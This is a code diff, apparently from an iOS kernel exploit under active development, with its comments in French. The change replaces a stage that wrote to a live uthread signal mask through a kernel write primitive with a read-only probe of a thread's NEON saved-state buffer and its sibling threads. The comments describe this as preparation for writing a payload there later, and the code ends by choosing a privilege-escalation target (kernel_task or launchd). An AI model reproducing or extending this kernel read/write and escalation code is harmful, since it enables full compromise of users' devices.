@@ -1784,7 +1784,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v171 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v172 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1860,65 +1860,107 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S9 (v171): F2-B atteint-il aussi le uthread ? =====
+        // ===== S10 (v172): l'etat NEON, en LECTURE SEULE =====
         //
-        // v170 a etabli que krw_kwrite64_f2b ecrit et restaure un champ vivant
-        // du PROC (p_sigcatch), alors que la famille « zero + max »
-        // (kwritebuf, kwrite64_exact) refuse ou fait paniquer le noyau.  Le fork
-        // ecrit aussi dans le uthread : on verifie que F2-B y arrive.
+        // Le fork lit thread+0x108 (etat sauvegarde) et thread+0x118 (etat NEON),
+        // puis ecrit sa charge utile dans le tampon NEON.  C'est la derniere
+        // cible d'ecriture non validee, et la plus delicate : le tampon est
+        // sauvegarde et restaure a chaque changement de contexte, donc on ne
+        // l'ecrit JAMAIS sur le thread qui s'execute -- seulement sur un thread
+        // bloque.
         //
-        // Cible : le qword a uthread+0xf8, qui contient uu_sigmask a +0xfc
-        // (confirme en v167).  On arme le bit 12 du demi-mot haut, soit le
-        // signal 13 (SIGPIPE) bloque sur notre thread : sans effet tant qu'on
-        // n'ecrit pas dans un tube casse, et on restaure aussitot.
-        //
-        // AUCUNE autre primitive d'ecriture n'est utilisee : F2-B uniquement.
+        // Ici : lecture seule, et un seul dereferencement, protege par trois
+        // gardes.  C'est la regle qui a manque en v152 : on ne lit jamais a une
+        // adresse dont la nature n'est pas verifiee.
+        //   1. le pointeur est dans la fenetre canonique du noyau
+        //   2. il est aligne sur 16 octets (arm_neon_saved_state_t)
+        //   3. il est proche de l'etat sauvegarde (meme allocation de thread)
         {
-            uint64_t myUthread = thread + 0x5d0;
-            uint64_t addr = myUthread + 0xf8;
-            uint64_t base = 0;
-            if (!safe(addr) ||
-                krw_kreadbuf(addr, &base, sizeof(base)) != KRWStatusOK) {
-                [self writeRunLog:@"S9 ABORT uthread+0xf8 illisible"];
+            uint64_t p108[2] = {0, 0};
+            uint64_t p118 = 0;
+            if (krw_kreadbuf(thread + 0x108, p108, sizeof(p108)) !=
+                KRWStatusOK) {
+                [self writeRunLog:@"S10 ABORT thread+0x108 illisible"];
                 goto b1b_done;
             }
             b1bOps++;
+            if (krw_kreadbuf(thread + 0x118, &p118, sizeof(p118)) !=
+                KRWStatusOK) {
+                [self writeRunLog:@"S10 ABORT thread+0x118 illisible"];
+                goto b1b_done;
+            }
+            b1bOps++;
+
+            uint64_t saved = dec39(p108[0]);
+            uint64_t upcb = dec39(p108[1]);
+            uint64_t neon = dec39(p118);
+            uint64_t gap = (neon > saved) ? (neon - saved) : (saved - neon);
+            BOOL neonOk = safe(neon) && ((neon & 0xf) == 0) && (gap < 0x100000);
+
             [self writeRunLog:[NSString stringWithFormat:
-                @"S9_READ uthread+0xf8=%#llx uu_sigmask=%#x ops=%d",
-                base, (uint32_t)(base >> 32), b1bOps]];
+                @"S10_PTRS +0x108=%#llx(dec %#llx) +0x110=%#llx(dec %#llx) "
+                @"+0x118=%#llx(dec %#llx) canon=%d/%d/%d ecart=%#llx "
+                @"neon_ok=%d ops=%d",
+                p108[0], saved, p108[1], upcb, p118, neon,
+                safe(saved) ? 1 : 0, safe(upcb) ? 1 : 0, safe(neon) ? 1 : 0,
+                gap, neonOk ? 1 : 0, b1bOps]];
 
-            if (sigExp) {
-                uint64_t armed = base | (0x1000ULL << 32);
-                int w = krw_kwrite64_f2b(addr, armed);
-                b1bOps++;
-                uint64_t back = 0;
-                int r = krw_kreadbuf(addr, &back, sizeof(back));
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S9_TRY f2b w=%d r=%d qword=%#llx bit12=%d "
-                    @"attendu=%#llx ops=%d",
-                    w, r, back, (back & (0x1000ULL << 32)) ? 1 : 0,
-                    armed, b1bOps]];
+            if (neonOk) {
+                uint8_t buf[32] = {0};
+                if (krw_kreadbuf(neon, buf, sizeof(buf)) == KRWStatusOK) {
+                    b1bOps++;
+                    uint32_t w[8] = {0};
+                    for (int j = 0; j < 8; j++) memcpy(&w[j], buf + j * 4, 4);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S10_NEON +0x00=%#x +0x04=%#x +0x08=%#x +0x0c=%#x "
+                        @"+0x10=%#x +0x14=%#x +0x18=%#x +0x1c=%#x ops=%d",
+                        w[0], w[1], w[2], w[3], w[4], w[5], w[6], w[7],
+                        b1bOps]];
+                } else {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S10_NEON lecture impossible a %#llx ops=%d",
+                        neon, b1bOps]];
+                }
+            }
 
-                int w2 = krw_kwrite64_f2b(addr, base);
+            // Les autres threads de notre proc : c'est sur l'un d'eux, bloque,
+            // que se fera le test d'ecriture de v173.
+            uint64_t headAddr = p + 0x90;
+            uint64_t rawFirst = 0;
+            if (safe(headAddr) &&
+                krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) ==
+                    KRWStatusOK) {
                 b1bOps++;
-                uint64_t back2 = 0;
-                int r2 = krw_kreadbuf(addr, &back2, sizeof(back2));
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S9_RESET f2b w=%d r=%d qword=%#llx identique=%d ops=%d",
-                    w2, r2, back2, (back2 == base) ? 1 : 0, b1bOps]];
+                uint64_t cur = dec39(rawFirst);
+                for (int i = 0; i < 8 && b1bOps < B1B_BUDGET - 4; i++) {
+                    if (!safe(cur)) break;
+                    uint64_t pair[2] = {0, 0};
+                    if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
+                        KRWStatusOK) {
+                        b1bOps++;
+                        break;
+                    }
+                    b1bOps++;
+                    uint64_t next = dec39(pair[0]);
+                    long long delta = (long long)(cur - thread);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S10_THR i=%d uthread=%#llx thread=%#llx delta=%lld "
+                        @"next=%#llx ops=%d",
+                        i, cur, cur - 0x5d0, delta, next, b1bOps]];
+                    if (!next) break;
+                    cur = next;
+                }
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S9_RESULT exp=%ld ops=%d budget=%d",
-                sigExp, b1bOps, B1B_BUDGET]];
+                @"S10_RESULT neon=%#llx neon_ok=%d ops=%d budget=%d",
+                neon, neonOk ? 1 : 0, b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v171: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v172: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
